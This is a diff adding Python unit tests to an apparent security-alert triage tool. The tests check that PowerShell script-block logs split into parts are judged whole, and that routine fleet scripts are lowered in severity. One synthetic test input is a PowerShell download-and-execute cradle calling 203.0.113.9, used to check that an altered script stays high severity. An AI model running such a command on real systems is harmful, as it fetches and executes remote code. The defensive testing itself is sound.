@@ -324,5 +324,79 @@ class RoutineFromLogStart(unittest.TestCase):                              # fix
         self.assertIn("first appears on 2026-03-21", f.summary)
 
 
+WINAPI = "Potential WinAPI Calls Via PowerShell Scripts"
+SCRIPT = "".join(f"$h{i} = [Native.Methods]::OpenProcessToken($p, {i}, [ref]$t)\r\n" for i in range(80))
+
+
+def script_rows(h, day, text=SCRIPT, parts=(1, 2), hour=2):
+    """One run of a script Windows logged in two parts, cut at a different place on each
+    host (a real case: part 1 of one module ended anywhere from 12,730 to 17,136 chars)."""
+    cut = 1500 + 37 * h
+    chunks = {1: text[:cut], 2: text[cut:]}
+    sbid = f"{h:08x}-0000-0000-0000-{day:012x}"
+    return [{**hay(WINAPI, at(day, hour, 0, n), "ScriptBlock: " + chunks[n], h=h, eid=4104,
+                   rec=h * 1000 + day * 10 + n, channel="Microsoft-Windows-PowerShell/Operational"),
+             "_Event": {"EventData": {"ScriptBlockId": sbid, "MessageNumber": n, "MessageTotal": 2,
+                                      "ScriptBlockText": chunks[n]}}}
+            for n in parts]
+
+
+class ScriptInParts(unittest.TestCase):                                    # 2026-12-16 deploy
+    """A script logged in parts is judged as the whole script: each part on its own text made
+    a script on 69 of 69 hosts 907 objects, and 215 rows high (2026-12-16 re-map)."""
+
+    def fleet(self, extra=(), skip=None):
+        rows = [r for h in range(1, 13) for d in (1, 2, 3, 4) if (h, d) != skip
+                for r in script_rows(h, d)]
+        return fuse({HAY: rows + list(extra)})
+
+    def test_a_script_cut_at_another_place_on_every_host_is_one_fleet_routine(self):
+        rows = titled(self.fleet(), WINAPI)
+        self.assertTrue(rows)
+        self.assertEqual({"medium"}, {f.severity for f in rows}, [f.title for f in rows if f.severity != "medium"])
+        self.assertEqual({"fleet-routine"}, {f.lowered_by["rule"] for f in rows})
+
+    def test_a_line_added_to_the_script_on_one_host_stays_high(self):
+        odd = script_rows(5, 3, SCRIPT + "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a')\r\n")
+        g = self.fleet(extra=odd, skip=(5, 3))
+        high = [f for f in titled(g, WINAPI) if f.severity == "high"]
+        self.assertEqual(["WS05"], [f.title.rsplit(" on ", 1)[1] for f in high])
+        self.assertEqual(at(3)[:10], high[0].ts[:10])
+
+    def test_a_script_with_a_part_missing_is_never_judged_as_the_whole(self):
+        g = self.fleet(extra=script_rows(6, 2, parts=(1,)), skip=(6, 2))
+        high = [f for f in titled(g, WINAPI) if f.severity == "high"]
+        self.assertEqual(["WS06"], [f.title.rsplit(" on ", 1)[1] for f in high])
+
+    def test_two_conflicting_copies_of_a_part_are_never_judged(self):
+        bad = script_rows(7, 2)
+        bad[1] = {**bad[1], "Details": bad[1]["Details"] + "Start-Process x.exe",
+                  "_Event": {"EventData": {**bad[1]["_Event"]["EventData"],
+                                           "ScriptBlockText": bad[1]["_Event"]["EventData"]["ScriptBlockText"] + "Start-Process x.exe"}},
+                  "RecordID": 999999}
+        g = self.fleet(extra=bad)
+        high = [f for f in titled(g, WINAPI) if f.severity == "high"]
+        self.assertEqual(["WS07"], [f.title.rsplit(" on ", 1)[1] for f in high])
+
+
+class FleetRoutinePerObject(unittest.TestCase):                            # 2026-12-16 deploy
+    def test_a_row_holding_two_fleet_routines_is_lowered(self):
+        # Hosts 1-6 run scripts A and B a minute apart (one episode: objects A and B), hosts
+        # 7-12 eight hours apart (an episode each). Counted per SET of objects, "A and B" was
+        # on 6 of 12 hosts and stayed high; each object is on all 12.
+        a = r"Cmdline: powershell.exe -ExecutionPolicy Bypass -File C:\ProgramData\Agent\inventory.ps1 ¦ Proc: C:\Windows\System32\powershell.exe"
+        b = r"Cmdline: powershell.exe -ExecutionPolicy Bypass -File C:\ProgramData\Agent\patching.ps1 ¦ Proc: C:\Windows\System32\powershell.exe"
+        rows = [r for h in range(1, 13) for d in (1, 2, 3, 4)
+                # a different hour each day: not a daily series (med_rows)
+                for r in (hay(ROUTINE, at(d, d * 5 % 24), a, h=h, rec=h * 1000 + d),
+                          hay(ROUTINE, at(d, d * 5 % 24, 1) if h <= 6 else at(d, d * 5 % 24 + 8), b,
+                              h=h, rec=h * 1000 + 500 + d))]
+        rows_ = titled(fuse({HAY: rows}), ROUTINE)
+        self.assertTrue(rows_)
+        self.assertEqual({"medium"}, {f.severity for f in rows_}, [f.title for f in rows_ if f.severity != "medium"])
+
+
+
+
 if __name__ == "__main__":
     unittest.main()
